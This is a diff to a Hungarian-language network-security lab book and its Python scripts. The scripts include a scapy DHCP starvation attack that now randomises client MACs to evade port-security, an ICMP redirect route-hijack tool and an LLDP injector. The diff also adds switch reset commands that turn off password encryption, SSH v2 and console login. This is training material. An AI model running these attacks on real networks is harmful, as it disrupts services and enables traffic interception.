@@ -861,7 +861,8 @@ Minden fázis tiszta baseline-ról indul. A `python push_config.py inventory.yml
 ``` yaml
 # ------------------------------------------------------------------
 # Explicit fázis-előkészítő reset: a mitigations.yml ÁLTAL BEÁLLÍTOTT
-# védelek kikapcsolása + dinamikus állapotok tisztítása.
+# védelek kikapcsolása (a 8. fázis console/SSH/jelszó-titkosítás állapotát is,
+# hogy a reset+baseline determinisztikus legyen) + dinamikus állapotok tisztítása.
 # A push_config.py --prepare N ezt tölti fel elsőként, majd a baseline-t
 # és az 1..N-1. fázis védelmeit. A {pc_w_mac} értékét a pusher csak a 10.
 # fázistól (amikor a statikus binding már releváns) kérdezi be.
@@ -873,6 +874,12 @@ S1:
     - no spanning-tree vlan 10 root primary
     - cdp run
     - ip http server
+    - no service password-encryption
+    - no ip ssh version 2
+    - line console 0
+    - no login
+    - no password
+    - exit
     - line vty 0 4
     - transport input telnet ssh
     - exit
@@ -923,6 +930,8 @@ S2:
     - no ip arp inspection vlan 10
     - no spanning-tree vlan 10 root secondary
     - cdp run
+    - no service password-encryption
+    - no ip ssh version 2
     - no ip source binding {pc_w_mac} vlan 20 172.16.20.10 interface FastEthernet0/1
     - line vty 0 4
     - transport input telnet ssh
@@ -1506,10 +1515,16 @@ Futtatás (Linux/macOS): sudo python dhcp_starve.py eth0 250
 Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\dhcp_starve.py "Ethernet" 250
 """
-import random, struct, sys
+import random, sys
 from scapy.all import Ether, IP, UDP, BOOTP, DHCP, sendp, conf
 
 from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
+
+def rand_client_mac():
+    """Véletlen 6 bájtos ügyfél-MAC a BOOTP.chaddr-hoz (a DHCP szerver
+    az első 6 bájtot használja kliens-azonosítóként)."""
+    return bytes(random.getrandbits(8) for _ in range(6))
 
 
 def main():
@@ -1520,9 +1535,11 @@ def main():
     conf.iface = iface
     real_mac = mac_of(iface)
     print(f"[*] {n} DHCPDISCOVER különböző ügyfél-MAC-okkal a(z) {iface}-n...")
+    print("    (a keret L2 forrás-MAC-je változatlan, így a port-security nem lép közbe)")
     for i in range(n):
-        chaddr = (bytes.fromhex(real_mac.replace(":", "")) +
-                  struct.pack(">IH", i, 0)).ljust(16, b"\x00")[:16]
+        # A BOOTP hlen=6, ezért a szerver csak az első 6 bájtot nézi:
+        # ott minden DISCOVERnek más MAC-nak kell lennie.
+        chaddr = rand_client_mac().ljust(16, b"\x00")
         sendp(Ether(dst="ff:ff:ff:ff:ff:ff", src=real_mac) /
               IP(src="0.0.0.0", dst="255.255.255.255") / UDP(sport=68, dport=67) /
               BOOTP(chaddr=chaddr, xid=random.randint(1, 2**32 - 1), flags=0x8000) /
@@ -1824,10 +1841,19 @@ def telnet_probe(ip):
     print(f"[*] Telnet-próba: {ip}:23 ...")
     try:
         s = socket.create_connection((ip, 23), timeout=3)
-        print(f"[!] NYITOTT TELNET: {s.recv(100)!r}")
-        s.close()
     except (socket.timeout, ConnectionRefusedError, OSError):
         print("[+] Telnet zárva/elutasítva — jó.")
+        return
+    # A kapcsolat felépülése önmagában NYITOTT portot jelent — a banner
+    # hiánya vagy késése nem állítható zárt portként (8. fázis).
+    with s:
+        print(f"[!] NYITOTT TELNET: {ip}:23 kapcsolódott")
+        try:
+            banner = s.recv(100)
+            if banner:
+                print(f"    Banner: {banner!r}")
+        except (socket.timeout, OSError):
+            print("    (banner nem érkezett — a port így is nyitott)")
 
 def main():
     ensure_utf8_stdout()
@@ -1965,10 +1991,16 @@ def show_lldp(pkt):
     print(f"[+] LLDPDU látva: {pkt[Ether].src}, {len(pkt)} bájt")
     print("    Payload (első 64 bájt):", bytes(pkt)[:64].hex())
 
+
+def iface_arg(args):
+    """A kapcsolók (`--inject`) nem interfésznév: az első nem-flag argumentum."""
+    return next((a for a in args if not a.startswith("--")), None)
+
+
 def main():
     ensure_utf8_stdout()
     ensure_privileges()
-    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    iface = pick_iface(iface_arg(sys.argv[1:]))
     conf.iface = iface
     our_mac = mac_of(iface)
     if "--inject" in sys.argv:
@@ -1999,6 +2031,10 @@ Futtatás (Linux/macOS): sudo python attacker/icmp_redirect.py eth0 <victim_ip> 
 Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\icmp_redirect.py "Ethernet" <victim_ip> <gateway_ip> [prefix]
 
+A [prefix] opcionális, alapértelmezése 8.8.8.8/32 — ez a könyvben használt
+`ip route get 8.8.8.8` megfigyelésnek megfelelő cél. Más célhoz add meg
+4. argumentumként (pl. 203.0.113.5/32).
+
 Megjegyzés: a demonstrációhoz az áldozat VM-en engedélyezni kell a redirecteket.
 Linux: sudo sysctl -w net.ipv4.conf.all.accept_redirects=1
 macOS/Windows: használj Linux áldozat VM-et a 12. fázishoz (lásd a könyv 22. részét).
@@ -2026,7 +2062,7 @@ def main():
               "python icmp_redirect.py <iface> <victim_ip> <gateway_ip> [prefix]",
               file=sys.stderr)
         sys.exit(1)
-    prefix = sys.argv[4] if len(sys.argv) > 4 else "0.0.0.0/0"
+    prefix = sys.argv[4] if len(sys.argv) > 4 else "8.8.8.8/32"
     conf.iface = iface
     try:
         vmac = resolve(victim, iface)
@@ -2494,6 +2530,8 @@ python push_config.py inventory.yml configs/mitigations.yml lldp-hardening
 ``` bash
 sudo python attacker/icmp_redirect.py eth0 <PC-V-IP> 172.16.10.1
 ```
+
+A 4. argumentum opcionális: alapértelmezés szerint a cél `8.8.8.8/32`, így a fenti parancs pontosan az alábbi `ip route get 8.8.8.8` megfigyelést eredményezi. Más célhoz add meg 4. argumentumként (pl. `203.0.113.5/32`).
 
 **(2) Megfigyelés:** a PC-V route-táblája a támadón át vezet — ellenőrzés a PC-V-n: Linux `ip route get 8.8.8.8` / `ip route`, macOS `netstat -rn`, Windows `route print`. Wireshark-szűrő: `icmp.type == 5`.\
 **(3) Védelem** (PC-A):
